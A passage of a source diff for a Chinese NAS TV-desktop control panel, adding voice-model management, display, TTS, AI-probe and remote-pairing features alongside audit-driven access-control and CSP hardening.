@@ -6774,7 +8085,11 @@ function refresh(){
     else $('btnInstall').disabled=false;
     if(ins.state==='running'&&!ops.running&&!panelOffline&&!$('msg').textContent)
       msg('msg','正在安装：桌面会在安装完成后自动启动',true);
-    }).catch(function(){panelOfflineTick();});
+    }catch(err){
+      console.error('refresh:',err);
+      setIfChanged($('warn'),'<div class="warn">页面渲染报错（面板本身是好的）：'+esc(err&&err.message||err)+'</div>',false);
+    }
+    }).catch(function(e){panelOfflineTick(e);});
 }
 
 function loadConf(){
@@ -7043,15 +8358,126 @@ function loadVoice(){
       var st='未启用';
       if(d.enabled){
         var e=d.engine||'auto';
+        var sense='本机 SenseVoice'+(d.sense_ready?'（已下载）':'（未下载，按语音键会回落 Vosk）');
         if(e==='http'||(e==='auto'&&d.http_url)) st='HTTP 识别：'+(d.http_url||'未填地址');
         else if(e==='command'&&d.command) st='本机命令识别';
-        else if(e==='vosk'&&d.vosk_model) st='Vosk 本地模型';
-        else if(e==='auto'||e==='vosk') st='本机 Vosk 中文小模型（随包内置）';
+        else if(e==='sensevoice') st=sense;
+        else if(e==='auto'&&d.sense_ready) st=sense;
+        else if(e==='vosk'&&d.vosk_model) st='Vosk 本地模型（'+d.vosk_model+'）';
+        else if(e==='auto'||e==='vosk') st='本机 Vosk 中文小模型（随包内置，兜底）';
         else st='还没配识别引擎（按语音键会提示未配置）';
       }
       if($('voiceState')) $('voiceState').textContent=st;
       if($('voiceKey')) $('voiceKey').value='';
     }).catch(function(){});
+}
+function vmMb(n){
+  n=Number(n)||0;
+  return n>=1024 ? (n/1024).toFixed(1)+'GB' : Math.round(n)+'MB';
+}
+var VM_TIMER=null, VM_LAST_STATE='';
+function vmEngineName(e){
+  return ({'http':'HTTP 接口','command':'本机命令','vosk':'Vosk 中文小模型',
+    'sensevoice':'SenseVoice','auto':'自动','mock':'联调'})[e]||(e||'-');
+}
+function vmRender(d){
+  var items=d.items||[], html='';
+  items.forEach(function(it){
+    var badge, acts='';
+    if(it.id==='vosk'){
+      badge = it.installed ? '<span class="badge b-on">已安装 · 随包</span>'
+                           : '<span class="badge b-off">磁盘上找不到</span>';
+      if(d.engine!=='vosk') acts+='<button class="ghost" onclick="vmUse(&#39;vosk&#39;)">切到 Vosk</button>';
+    }else{
+      if(!it.installed) badge='<span class="badge b-off">未安装</span>';
+      else if(it.verified) badge='<span class="badge b-on">已安装 · 校验通过</span>';
+      else badge='<span class="badge b-busy">已安装 · 待校验</span>';
+      if(!it.installed){
+        acts+='<button onclick="vmDownload(&#39;sensevoice&#39;)">下载 '+vmMb(it.download_mb)+'</button>';
+      }else{
+        if(d.engine!=='sensevoice') acts+='<button onclick="vmUse(&#39;sensevoice&#39;)">切到 SenseVoice</button>';
+        acts+='<button class="ghost" onclick="vmVerify(&#39;sensevoice&#39;)">重新校验</button>';
+        acts+='<button class="ghost" onclick="vmDelete(&#39;sensevoice&#39;)">删除</button>';
+      }
+    }
+    var when = (it.verified_at && it.id==='sensevoice') ? ('校验时间：'+it.verified_at) : '';
+    html+='<div style="border-bottom:1px solid #eee;padding:10px 0">'
+      +'<div style="display:flex;gap:12px;align-items:center;flex-wrap:wrap">'
+      +'<b>'+esc(it.name)+'</b><span class="sub">占用 '+vmMb(it.size_mb)+'</span>'
+      +badge+'<span style="flex:1"></span>'+acts+'</div>'
+      +'<div class="hint">'+esc(it.desc)+'</div>'
+      +'<div class="sub">目录：'+esc(it.path)+(when?('　'+esc(when)):'')+'</div></div>';
+  });
+  html+='<div class="sub" style="margin-top:10px">当前引擎：<b>'+esc(vmEngineName(d.effective))+'</b>'
+       +'　磁盘剩余 '+vmMb(d.free_mb)+'　下载源：hf-mirror.com / pypi.org</div>';
+  if($('vmList')) $('vmList').innerHTML=html;
+  if($('vmThreads')&&d.threads) $('vmThreads').value=String(d.threads);
+}
+function loadModels(){
+  fetch('/api/voice-models',{credentials:'same-origin'}).then(function(r){return r.json();})
+    .then(function(d){
+      if(!d||!d.ok){ return; }
+      vmRender(d);
+      if(d.job&&d.job.running) vmPollStart();
+    }).catch(function(){});
+}
+function vmAct(path,body){
+  post(path,body||{},function(r){
+    if(!r.ok){ msg('vmMsg', r.error||'操作失败', false); loadModels(); return; }
+    msg('vmMsg','任务已开始…',true); loadModels(); vmPollStart();
+  });
+}
+function vmDownload(id){
+  if(!confirm('下载 SenseVoice 约 253MB（模型 239MB + 推理库 14MB），期间电视语音仍可用 Vosk。开始下载？')) return;
+  vmAct('/api/voice-models/download',{id:id});
+}
+function vmVerify(id){ vmAct('/api/voice-models/verify',{id:id}); }
+function vmDelete(id){
+  if(!confirm('删除已下载的 SenseVoice 模型与推理库？当前引擎会自动回落到 Vosk。')) return;
+  vmAct('/api/voice-models/delete',{id:id});
+}
+function vmUse(engine){ vmAct('/api/voice-models/use',{engine:engine}); }
+function vmPollStart(){
+  if(VM_TIMER) return;
+  vmPoll();
+  VM_TIMER=setInterval(vmPoll,1000);
+}
+function vmPollStop(){ if(VM_TIMER){clearInterval(VM_TIMER);VM_TIMER=null;} }
+function vmPoll(){
+  fetch('/api/voice-models/progress',{credentials:'same-origin'}).then(function(r){return r.json();})
+    .then(function(d){
+      var j=(d&&d.job)||{};
+      if(j.running){
+        VM_LAST_STATE=j.state;
+        if($('vmProgRow')) $('vmProgRow').style.display='flex';
+        if($('vmBar')) $('vmBar').style.width=(j.pct||0)+'%';
+        var sp=j.speed?((j.speed/1048576).toFixed(2)+' MB/s'):'';
+        if($('vmPct')) $('vmPct').textContent=(j.pct||0)+'%　'+(j.step||'')+(sp?('　'+sp):'');
+        return;
+      }
+      vmPollStop();
+      if($('vmProgRow')) $('vmProgRow').style.display='none';
+      if(j.state==='done'&&VM_LAST_STATE!=='done'){
+        msg('vmMsg', j.step||'完成', true); loadModels(); loadVoice();
+      }else if(j.state==='error'&&VM_LAST_STATE!=='error'){
+        msg('vmMsg', j.error||'失败', false); loadModels();
+      }else if(j.state==='cancelled'&&VM_LAST_STATE!=='cancelled'){
+        msg('vmMsg','已取消', false); loadModels();
+      }
+      VM_LAST_STATE=j.state;
+    }).catch(function(){});
+}
+if($('vmCancel')){
+  $('vmCancel').onclick=function(){ post('/api/voice-models/cancel',{},function(){ loadModels(); }); };
+}
+if($('vmSaveThreads')){
+  $('vmSaveThreads').onclick=function(){
+    var n=parseInt($('vmThreads').value,10);
+    if(!n||n<1||n>8){ msg('vmMsg','线程数要在 1~8 之间', false); return; }
+    post('/api/voice',{sense_threads:n},function(r){
+      msg('vmMsg', r.ok?'已保存，下一次识别生效':'保存失败：'+(r.error||''), r.ok);
+    });
+  };
 }
 if($('voiceSave')){
   $('voiceSave').onclick=function(){
@@ -7082,8 +8508,56 @@ if($('wakeSave')){
     });
   };
 }
+function dpFill(d){
+  var cur=$('dpCur'), sel=$('dpMode');
+  if(!d||!d.ok){
+    if(cur){cur.className='badge b-off';cur.textContent=d&&d.error?d.error:'不可用';}
+    if(sel) sel.innerHTML='';
+    return;
+  }
+  var curTxt=(d.current?d.current:'-')+(d.rate?('@'+d.rate+'Hz'):'');
+  if(cur){cur.className='badge b-on';cur.textContent=curTxt;}
+  if($('dpAuto')) $('dpAuto').textContent='自动会选：'+(d.auto||'（无合适档位）')+'　输出 '+d.output;
+  if(!sel) return;
+  var opts=[['auto','自动（推荐）']];
+  (d.modes||[]).forEach(function(m){
+    if(!m.wide) return;                       // 4:3 档位不列，选了会变形
+    var rs=(m.rates||[]).filter(function(h){return h>=50;});
+    if(!rs.length) rs=m.rates||[];
+    rs.forEach(function(h){opts.push([m.res+'@'+h, m.res+' @ '+h+'Hz']);});
+  });
+  opts.push(['off','不调整（保持当前）']);
+  var keep=d.want||'auto';
+  var html='';
+  var hit=false;
+  opts.forEach(function(o){
+    var selAttr='';
+    if(String(o[0])===String(keep)){selAttr=' selected';hit=true;}
+    html+='<option value="'+esc(o[0])+'"'+selAttr+'>'+esc(o[1])+'</option>';
+  });
+  if(!hit) html='<option value="'+esc(keep)+'">当前设置：'+esc(keep)+'</option>'+html;
+  sel.innerHTML=html;
+}
+function loadDisplay(){
+  fetch('/api/display',{credentials:'same-origin'}).then(function(r){return r.json();})
+    .then(dpFill).catch(function(){});
+}
+if($('dpSave')){
+  $('dpSave').onclick=function(){
+    var v=$('dpMode')?$('dpMode').value:'auto';
+    msg('dpMsg','正在切换…',true);
+    post('/api/display',{mode:v},function(r){
+      if(!r.ok){ msg('dpMsg', r.error||'切换失败', false); return; }
+      dpFill(r);
+      if(r.warn){ msg('dpMsg', r.warn, false); return; }
+      msg('dpMsg','已切到 '+(r.current||'?')+(r.rate?('@'+r.rate+'Hz'):'')+'，下次启动桌面仍按这个设置。',true);
+    });
+  };
+}
 loadLive();
 loadVoice();
+loadDisplay();
+loadModels();
 loadApps();
 
 $('btnSave').onclick=function(){
@@ -7236,6 +8710,12 @@ function aiFill(d){
   if($('aiBase') && !$('aiBase').value) $('aiBase').value=d.base||'';
   if($('aiModel') && !$('aiModel').value) $('aiModel').value=d.model||'';
   if($('aiPrompt') && !$('aiPrompt').value) $('aiPrompt').value=d.prompt||'';
+  if($('aiSearch')) $('aiSearch').value=d.search?'1':'0';
+  if($('aiSearchEngine') && d.search_engine) $('aiSearchEngine').value=d.search_engine;
+  if($('aiSearchBase') && !$('aiSearchBase').value) $('aiSearchBase').value=d.search_base||'';
+  if($('aiCity') && !$('aiCity').value) $('aiCity').value=d.weather_city||'';
+  if($('aiSearchKeyHint')) $('aiSearchKeyHint').textContent=d.has_search_key
+    ? ('已保存 '+d.search_key+'（留空不改）') : '没填就用免 key 的 360 搜索';
   if($('aiKeyHint')) $('aiKeyHint').textContent=d.has_key
     ? ('已保存 '+d.key+'（留空不改）') : '尚未保存密钥（本地模型可留空）';
   if($('aiSend') && !d.configured) $('aiSend').disabled=true;
@@ -7248,18 +8728,51 @@ function aiLoad(){
     if(b){ b.className='badge b-off'; b.textContent='读取失败'; }
   });
 }
+var AIMODELS=[];
+function aiFilterModels(){
+  var sel=$('aiModelSel'); if(!sel) return;
+  var f=$('aiModelFilter');
+  var kw=(f?f.value:'').trim().toLowerCase();
+  var cur=($('aiModel')?$('aiModel').value:'');
+  var items=AIMODELS.filter(function(x){return !kw||x.toLowerCase().indexOf(kw)>=0;});
+  sel.innerHTML=items.map(function(x){
+    return '<option'+(x===cur?' selected':'')+'>'+esc(x)+'</option>';}).join('');
+  if($('aiModelCount'))
+    $('aiModelCount').textContent=items.length+' / '+AIMODELS.length+' 个';
+}
+function aiProbeList(fill){
+  var base=($('aiBase')?$('aiBase').value:'').trim();
+  var key=($('aiKey')?$('aiKey').value:'').trim();
+  msg('aiProbeMsg', fill?'获取模型中（首次拉列表可能几秒）…':'正在连接…', true);
+  post('/api/ai/probe',{base:base,key:key,cache:fill?1:0},function(r){
+    if(!r||r.ok===false){ msg('aiProbeMsg',(r&&r.error)||'连接失败',false); return; }
+    var ms=r.models||[];
+    msg('aiProbeMsg','连接成功：'+(r.ms!=null?(r.ms+' ms，'):'')+ms.length+' 个模型',true);
+    if(fill){
+      AIMODELS=ms.slice();
+      if($('aiModelRow')) $('aiModelRow').style.display=ms.length?'':'none';
+      aiFilterModels();
+    }
+  });
+}
 function aiSave(){
   var body={
     base:($('aiBase')?$('aiBase').value:''),
     key:($('aiKey')?$('aiKey').value:''),
     model:($('aiModel')?$('aiModel').value:''),
-    prompt:($('aiPrompt')?$('aiPrompt').value:'')
+    prompt:($('aiPrompt')?$('aiPrompt').value:''),
+    search:($('aiSearch')?$('aiSearch').value:'1'),
+    search_engine:($('aiSearchEngine')?$('aiSearchEngine').value:'auto'),
+    search_key:($('aiSearchKey')?$('aiSearchKey').value:''),
+    search_base:($('aiSearchBase')?$('aiSearchBase').value:''),
+    weather_city:($('aiCity')?$('aiCity').value:'')
   };
   msg('aiSaveMsg','保存中…',true);
   post('/api/ai/config',body,function(r){
     if(!r||r.ok===false){ msg('aiSaveMsg',(r&&r.error)||'保存失败',false); return; }
     msg('aiSaveMsg','已保存',true);
     if($('aiKey')) $('aiKey').value='';
+    if($('aiSearchKey')) $('aiSearchKey').value='';
     aiFill(r.status||{});
     aiLoad();
   });
@@ -7292,10 +8805,66 @@ function aiSend(){
   });
 }
 if($('aiSave')) $('aiSave').onclick=aiSave;
+if($('aiProbe')) $('aiProbe').onclick=function(){aiProbeList(false);};
+if($('aiModels')) $('aiModels').onclick=function(){aiProbeList(true);};
+if($('aiModelSel')) $('aiModelSel').onchange=function(){
+  if($('aiModel')) $('aiModel').value=this.value;};
 if($('aiSend')) $('aiSend').onclick=aiSend;
 if($('aiClear')) $('aiClear').onclick=function(){
   AIHIST=[]; aiPaint(); msg('aiMsg','已清空',true);};
 aiLoad();
+
+// ---------------- 回答语音（播音腔音色） ----------------
+function ttFill(d){
+  if(!d) return;
+  var b=$('ttSt'), note=$('ttNote');
+  if(b){
+    if(d.available && d.engine){
+      b.className='badge b-on';
+      b.textContent = d.engine==='edge-tts' ? '播音腔'
+                    : (d.engine==='espeak-ng' ? '机械音' : (d.engine||'未知'));
+      if(note) note.textContent = d.engine==='edge-tts'
+        ? ('微软神经语音 · ' + (d.voice||''))
+        : (d.available ? '克隆/机械音（断网时的兜底）' : '模块未加载');
+    }else{
+      b.className='badge b-off'; b.textContent='不可用';
+      if(note) note.textContent=d.error||'';
+    }
+  }
+  var sel=$('ttVoice');
+  if(sel && d.voices && d.voices.length){
+    var cur=d.voice||'';
+    var h='';
+    d.voices.forEach(function(v){
+      h+='<option value="'+esc(v.id)+'"'+(v.id===cur?' selected':'')+'>'+esc(v.label)+'</option>';
+    });
+    sel.innerHTML=h;
+  }
+}
+function ttLoad(){
+  fetch('/api/tts/status',{credentials:'same-origin'}).then(function(r){return r.json();})
+  .then(ttFill)
+  .catch(function(){
+    var b=$('ttSt');
+    if(b){ b.className='badge b-off'; b.textContent='读取失败'; }
+  });
+}
+if($('ttSave')) $('ttSave').onclick=function(){
+  var sel=$('ttVoice'); if(!sel) return;
+  msg('ttMsg','保存中…',null);
+  post('/api/tts/config',{voice:sel.value},function(r){
+    if(r && r.ok){ msg('ttMsg','已保存：'+sel.options[sel.selectedIndex].text,true); ttFill(r.status); }
+    else msg('ttMsg','保存失败：'+((r&&r.error)||'未知原因'),false);
+  });
+};
+if($('ttTest')) $('ttTest').onclick=function(){
+  msg('ttMsg','让电视念一句…',null);
+  post('/api/tts/test',{},function(r){
+    if(r && r.ok) msg('ttMsg','已经让电视开口了，注意听',true);
+    else msg('ttMsg','试听失败：'+((r&&r.error)||'未知原因'),false);
+  });
+};
+ttLoad();
 
 // ---------------- 分类标签 ----------------
 function showTab(name){
@@ -7355,6 +8924,24 @@ function loadMediaTv(){
       if($('tvPath')) $('tvPath').textContent=d.path||'（还没生成）';
     }).catch(function(){});
 }
+if($('pairOpen')){
+  $('pairOpen').onclick=function(){
+    post('/api/remote/pair', {seconds:120}, function(r){
+      if(!r||r.ok===false){ msg('pairMsg',(r&&r.error)||'打开失败',false); return; }
+      msg('pairMsg','已打开，2 分钟内可以在手机上重新扫码/扫描设备',true);
+      loadPair();
+    });
+  };
+}
+function loadPair(){
+  fetch('/api/remote/ping',{credentials:'same-origin'}).then(function(r){return r.json();})
+    .then(function(r){
+      var st=$('pairState'); if(!st) return;
+      if(r&&r.pair_left>0){ st.textContent='配对窗口开放中，还剩 '+r.pair_left+' 秒'; }
+      else { st.textContent='配对窗口已关闭（已配对的手机不受影响）'; }
+    }).catch(function(){});
+}
+loadPair();
 if($('tvSave')){
   $('tvSave').onclick=function(){
     var body={server:($('tvServer').value||'').trim(), username:($('tvUser').value||'').trim(),
@@ -7401,6 +8988,27 @@ loadMediaTv();
 loadConf();refresh();setInterval(refresh,2000);
 </script></body></html>"""
 
+# 空密码 + 非内网来源时的落地页。这里不能给登录表单：面板根本没有密码可对，
+# 表单提交也只会跳回本页，用户会卡在死循环里，所以直接说清原因和两条出路。
+NO_PASSWORD_PAGE = """<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8">
+<title>飞牛TV桌面 - 需要设置密码</title><style>
+body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;
+ background:#f5f6f8;font:14px/1.6 sans-serif}
+.box{background:#fff;border:1px solid #e3e5e8;border-radius:8px;padding:26px;width:380px}
+h1{font-size:17px;margin:0 0 12px}
+p{color:#555;font-size:13px;margin:8px 0}
+code{background:#f0f1f3;padding:1px 5px;border-radius:3px}
+</style></head><body><div class="box">
+<h1>面板未设密码，已拒绝这次外部访问</h1>
+<p>「飞牛TV桌面」面板在<strong>没设密码</strong>时只接受局域网内的访问。
+经飞牛统一网关（App / Web UI / FN Connect）进来的请求要先过 fnOS 管理员登录，
+所以那一跳是放行的；这里挡的是<strong>端口映射、反向代理</strong>这类绕过网关、
+直接打到 18620 的连接。</p>
+<p>要在这类直连场景下访问，请先在局域网内打开面板，在「设置 → 面板访问密码」里设一个密码。</p>
+<p>只想在电视上改设置的话，用电视端的「桌面面板」磁贴即可，那里走本机回环，不受影响。</p>
+</div></body></html>"""
+
+
 LOGIN_PAGE = """<!DOCTYPE html><html lang="zh-CN"><head><meta charset="utf-8">
 <title>飞牛TV桌面 - 访问验证</title><style>
 body{margin:0;height:100vh;display:flex;align-items:center;justify-content:center;
@@ -7420,10 +9028,12 @@ p{color:#888;font-size:12px;margin:10px 0 0}
 
 
 # 只放行「本机自己人」的接口前缀：/api/ai/* 是电视语音问 AI，/api/app-start 是
-# 电视端请面板去应用中心启动上游应用（光鸭云盘磁贴）。三个条件同时成立才放行：
+# 电视端请面板去应用中心启动上游应用（光鸭云盘磁贴），/api/tv-voice 是应用安装
+# 时用 fnos-tv-voice-register 登记自己的语音能力。三个条件同时成立才放行：
 # 对端回环、Host 回环、无 X-Forwarded-*（见 _local_api_ok）。
 LOCAL_API_PREFIX = "/api/ai/"
 LOCAL_APP_PREFIX = "/api/app-start"
+LOCAL_VOICE_PREFIX = "/api/tv-voice"
 
 
 class Handler(BaseHTTPRequestHandler):
@@ -7467,10 +9077,55 @@ class Handler(BaseHTTPRequestHandler):
                 return val
         return ""
 
+    def _auth_hint(self):
+        """401 的提示语：空密码被公网请求挡下来时，要说清为什么。"""
+        if self._password():
+            return "需要面板密码"
+        return "面板未设密码，只接受内网访问；从公网使用请先在面板里设置密码"
+
+    def _peer_local(self):
+        """请求来源是不是「本机/内网」。
+
+        审计 2026-12-09（F-02）：面板默认空密码（局域网免密是用户拍板的
+        产品语义），但它又监听 0.0.0.0，还挂在统一网关后面。空密码 + 公网
+        可达 = 任何人都是面板管理员，而面板能存原生应用命令。这里不改变
+        「局域网免密」这件事本身，只把「公网」从这条语义里摘出去。
+        unix socket 是统一网关：它确实在 NAS 后面，但那个 socket 是 0666，
+        本机任何用户（包括低权限的普通账号）都能直连，前面并没有"已登录"
+        这件事可依赖，而面板进程是 root。所以空密码时 unix/匿名对端不算
+        本机，必须先在面板里设密码。
+        """
+        try:
+            peer = str((self.client_address or ("",))[0])
+        except (IndexError, TypeError):
+            return False
+        if peer.startswith("unix:"):
+            # 统一网关（trim_http_cgi，以 root 跑）经 app.sock 转发进来。socket
+            # 已经是 0600 root-only（见 cmd_serve），能连上来的只有网关；而网关
+            # 对 /app/fnos-desktop 是 is_admin_only，能走到这一步说明已经过了
+            # fnOS 的管理员登录。所以这一跳可以按「本机」放行，否则手机 App
+            # 在自家局域网里也会被那句「面板未设密码，已拒绝这次外部访问」挡住。
+            try:
+                uid = int(peer.split(":")[1])
+            except (IndexError, ValueError):
+                return False
+            return uid == 0
+        if peer in ("unix", "", "localhost"):
+            return False
+        try:
+            ip = ipaddress.ip_address(peer)
+        except ValueError:
+            return False
+        if ip.version == 6 and ip.ipv4_mapped is not None:
+            ip = ip.ipv4_mapped
+        return bool(ip.is_private or ip.is_loopback or ip.is_link_local)
+
     def _auth_ok(self, query=None):
         want = self._password()
         if not want:
-            return True                      # 未设密码：局域网内开放（见向导说明）
+            # 未设密码：局域网内开放（见向导说明）。但只对局域网/本机成立——
+            # 端口映射、公网反代进来的请求一律要求先设密码。
+            return self._peer_local()
         # 审计 2026-11-24：只认 Cookie，不再接受 ?p=<token>。
         # 旧入口会让 token 出现在 URL/历史/Referer 里；panel 页面固定 "/"，
         # 没有任何必须走 query 的链路。
@@ -7496,7 +9151,16 @@ class Handler(BaseHTTPRequestHandler):
     # 不会因为「代理把 Host 改写成 127.0.0.1」而被误放行。
     def _local_api_ok(self, path):
         path = str(path or "")
-        if not (path.startswith(LOCAL_API_PREFIX) or path == LOCAL_APP_PREFIX):
+        # 审计 2026-12-09（F-04）：改 /api/ai/config 是「写」——把 Base URL
+        # 改成攻击者主机，下一次 chat 面板就会把已保存的 Bearer Key 带过去。
+        # 这条必须管理员认证；电视端只读 status / 只发 chat，不需要它。
+        if path.rstrip("/") == "/api/ai/config":
+            return False
+        # 同理：改回答语音的音色也得管理员认证，不然内网谁都能把电视声音换掉
+        if path.rstrip("/") == "/api/tts/config":
+            return False
+        if not (path.startswith(LOCAL_API_PREFIX) or path == LOCAL_APP_PREFIX
+                or path == LOCAL_VOICE_PREFIX):
             return False
         try:
             peer = (self.client_address or ("",))[0]
@@ -7539,6 +9203,16 @@ class Handler(BaseHTTPRequestHandler):
             self.send_header("Cache-Control", "no-store")
             self.send_header("Referrer-Policy", "no-referrer")
             self.send_header("X-Content-Type-Options", "nosniff")
+            # 审计 v2 F-19D：面板没有浏览器侧的第二道防线——任何 HTML 页面
+            # （包括被网关代理出来的第三方页）都能把它嵌进 iframe 做点击劫持，
+            # 页面里的 <base>/插件也完全不受限。这里只加「不改变现有页面行为」
+            # 的那几条：frame-ancestors 限同源（网关代理是同源，不会打断应用
+            # 中心 iframe）、禁 base 改写、禁插件。script-src 不动，面板本身
+            # 就靠内联脚本，收紧会直接打不开。
+            self.send_header(
+                "Content-Security-Policy",
+                "frame-ancestors 'self'; base-uri 'none'; "
+                "object-src 'none'; form-action 'self'")
             self.end_headers()
             self.wfile.write(body)
         except (BrokenPipeError, ConnectionResetError):
@@ -7625,9 +9299,14 @@ class Handler(BaseHTTPRequestHandler):
 
         if not self._auth_ok(query) and not self._local_api_ok(path):
             if path == "/":
-                self._send(200, LOGIN_PAGE, "text/html; charset=utf-8")
+                if not self._password():
+                    self._send(200, NO_PASSWORD_PAGE, "text/html; charset=utf-8")
+                else:
+                    self._send(200, LOGIN_PAGE.replace("__ERROR__", ""),
+                               "text/html; charset=utf-8")
                 return
-            self._json({"ok": False, "auth_required": True, "error": "需要面板密码"}, 401)
+            self._json({"ok": False, "auth_required": True,
+                        "error": self._auth_hint()}, 401)
             return
 
         if path == "/":
@@ -7635,7 +9314,13 @@ class Handler(BaseHTTPRequestHandler):
             return
 
         if path == "/api/remote/ping":
-            self._json(remote_agent_cmd({"t": "state"}))
+            st = remote_agent_cmd({"t": "state"})
+            st["pair_left"] = remote_pair_left()
+            self._json(st)
+            return
+
+        if path == "/api/display":
+            self._json(display_state())
             return
 
         if path == "/api/status":
@@ -7643,14 +9328,11 @@ class Handler(BaseHTTPRequestHandler):
             return
 
         if path == "/api/config":
-            conf = read_conf()
-            conf["panel_pwd"] = ""
+            conf = redact_conf(read_conf())
             # 密码一律不回传给页面：面板 HTML 里只要带了明文密码，任何一个
             # 能读到页面的人（或一次误截图）就等于拿到了 NAS 凭据。
             # 页面需要知道的只是「存没存」——够用来显示状态了。
-            conf["nas_pass_set"] = bool(str(conf.get("nas_pass") or ""))
-            conf["nas_pass"] = ""
-            self._json(dict(conf, panel_pwd_set=bool(read_conf().get("panel_pwd"))))
+            self._json(conf)
             return
 
         if path == "/api/installed-apps":
@@ -7674,11 +9356,24 @@ class Handler(BaseHTTPRequestHandler):
             self._json(st)
             return
 
+        if path == "/api/tts/status":
+            self._json(tts_status_payload())
+            return
+
         if path == "/api/voice":
             data = read_voice_config()
             out = voice_public_config(data)
             out["ok"] = True
             self._json(out)
+            return
+
+        if path == "/api/voice-models":
+            self._json(voice_models_payload())
+            return
+
+        if path == "/api/voice-models/progress":
+            # 下载时页面 1 秒轮询一次这个接口，只回内存里的任务状态，不扫盘。
+            self._json({"ok": True, "job": _voice_job_pub()})
             return
 
         if path == "/api/mediatv":
@@ -7837,7 +9532,8 @@ class Handler(BaseHTTPRequestHandler):
             return
 
         if not self._auth_ok(query) and not self._local_api_ok(path):
-            self._json({"ok": False, "auth_required": True, "error": "需要面板密码"}, 401)
+            self._json({"ok": False, "auth_required": True,
+                        "error": self._auth_hint()}, 401)
             return
 
         if path == "/api/remote/voice":
@@ -7853,6 +9549,23 @@ class Handler(BaseHTTPRequestHandler):
             return
 
         data = self._body()
+
+        if path == "/api/remote/pair":
+            # 审计 F-05：遥控配对只在"窗口期"内发 token。窗口由面板按钮开，
+            # 时长默认 120 秒，到期自动失效（文件里存的是到期时间戳）。
+            secs = 120
+            if isinstance(data, dict):
+                try:
+                    secs = int(data.get("seconds") or 120)
+                except (TypeError, ValueError):
+                    secs = 120
+            try:
+                secs = remote_pair_open(secs)
+            except (safe_paths.UnsafePath, OSError) as exc:
+                self._json({"ok": False, "error": "写配对窗口失败：%s" % exc}, 500)
+                return
+            self._json({"ok": True, "seconds": secs, "pair_left": secs})
+            return
 
         if path == "/api/mediatv/save":
             if not isinstance(data, dict):
@@ -8037,6 +9750,65 @@ class Handler(BaseHTTPRequestHandler):
                         "updated": info["updated"]})
             return
 
+        elif path == "/api/ai/probe":
+            # 测连接 + 拉模型列表。地址/密钥没传就用已保存的那份：
+            # 「测试连接」不该逼用户先把表单存一遍。
+            if ai_bridge is None:
+                self._json({"ok": False, "error": "AI 模块未加载：%s" % AI_IMPORT_ERROR}, 500)
+                return
+            cfg = ai_bridge.load_config()
+            base = str(data.get("base") or "").strip() or cfg.get("base", "")
+            key = str(data.get("key") or "").strip() or cfg.get("key", "")
+            try:
+                ok, models, err, ms = ai_bridge.probe(
+                    base, key, use_cache=bool(data.get("cache")))
+            except Exception as exc:                 # noqa: BLE001
+                self._json({"ok": False, "error": "探测失败：%r" % (exc,)}, 500)
+                return
+            log("AI 测试连接：base=%s 结果=%s 模型=%d 耗时=%dms"
+                % (base or "(空)", "成功" if ok else err, len(models), ms))
+            self._json({"ok": ok, "models": models, "error": err, "ms": ms,
+                        "base": base})
+            return
+
+        elif path == "/api/tts/config":
+            voice = str(data.get("voice") or "").strip()
+            if not voice:
+                self._json({"ok": False, "error": "音色不能为空"}, 400)
+                return
+            if not re.match(r"^[A-Za-z]{2,3}-[A-Za-z]{2,4}(-[A-Za-z]+)?-[A-Za-z]+Neural$",
+                            voice):
+                self._json({"ok": False, "error": "音色名不合法：%s" % voice}, 400)
+                return
+            conf = read_conf()
+            conf["tts_voice"] = voice
+            try:
+                write_conf(conf)
+            except (OSError, ValueError) as exc:
+                self._json({"ok": False, "error": "保存失败：%r" % (exc,)}, 500)
+                return
+            # desktop.conf 是 0600 root 的，电视那边（普通用户）读不到，
+            # 另写一份 0644 的 voice.txt 给运行时，否则面板改了不生效。
+            runtime_ok = False
+            if tts_engine is not None:
+                runtime_ok = tts_engine.set_runtime_voice(voice)
+            log("回答语音音色已改为：%s（运行时%s）"
+                % (voice, "已同步" if runtime_ok else "没写进 voice.txt"))
+            self._json({"ok": True, "status": tts_status_payload()})
+            return
+
+        elif path == "/api/tts/test":
+            text = str(data.get("text") or "").strip()
+            if not text:
+                text = "这就是电视上的播报声音，现在用的是%s。" % tts_voice_current()
+            data2, err = ctl_speak(text[:120])
+            if data2 is None:
+                self._json({"ok": False, "error": err}, 502)
+                return
+            log("回答语音试听：%s" % text[:40])
+            self._json({"ok": True, "text": text[:120]})
+            return
+
         elif path == "/api/ai/config":
             if ai_bridge is None:
                 self._json({"ok": False, "error": "AI 模块未加载：%s" % AI_IMPORT_ERROR}, 500)
@@ -8046,9 +9818,18 @@ class Handler(BaseHTTPRequestHandler):
                 self._json({"ok": False,
                             "error": "接口地址要以 http:// 或 https:// 开头"}, 400)
                 return
+            for k in ("search_base",):
+                val = str(data.get(k) or "").strip()
+                if val and not val.lower().startswith(("http://", "https://")):
+                    self._json({"ok": False,
+                                "error": "SearXNG 地址要以 http:// 或 https:// 开头"}, 400)
+                    return
+            keys = ("base", "key", "model", "prompt", "search", "search_engine",
+                    "search_key", "search_base", "weather_city")
+            # 只提交来的字段才动，缺的不清空（别的客户端可能只传一部分）
+            patch = {k: data[k] for k in keys if k in data}
             try:
-                ai_bridge.save_config({k: data.get(k, "")
-                                       for k in ("base", "key", "model", "prompt")})
+                ai_bridge.save_config(patch)
             except OSError as exc:
                 self._json({"ok": False, "error": "保存失败：%r" % (exc,)}, 500)
                 return
@@ -8085,6 +9866,17 @@ class Handler(BaseHTTPRequestHandler):
                 if ctx:
                     q = "\n\n".join(ctx) + "\n\n现在问：" + q
             log("AI 提问 %d 字" % len(q))
+            if data.get("route"):
+                # 二次识别：桌面规则没看懂的句子，让模型决定是「给指令」还是
+                # 「直接回答」。回包仍是 answer 字段，命令放 route 里。
+                ok, payload, meta = ai_bridge.route(q, timeout=120)
+                log("AI 路由 %s %s 用时 %ss"
+                    % ("成功" if ok else "失败", payload.get("kind"),
+                       meta.get("seconds")))
+                self._json({"ok": ok,
+                            "answer": payload.get("text") or "",
+                            "route": payload, "meta": meta})
+                return
             ok, text, meta = ai_bridge.ask(q, timeout=120)
             log("AI 回答 %s 用时 %ss %s" % ("成功" if ok else "失败",
                                             meta.get("seconds"), meta.get("stopped")))
@@ -8098,6 +9890,48 @@ class Handler(BaseHTTPRequestHandler):
                 self._json({"ok": False, "error": str(exc)}, 400)
                 return
             out = voice_public_config(saved)
+            out["ok"] = True
+            self._json(out)
+            return
+
+        elif path == "/api/voice-models/download":
+            try:
+                _voice_start("download")
+            except ValueError as exc:
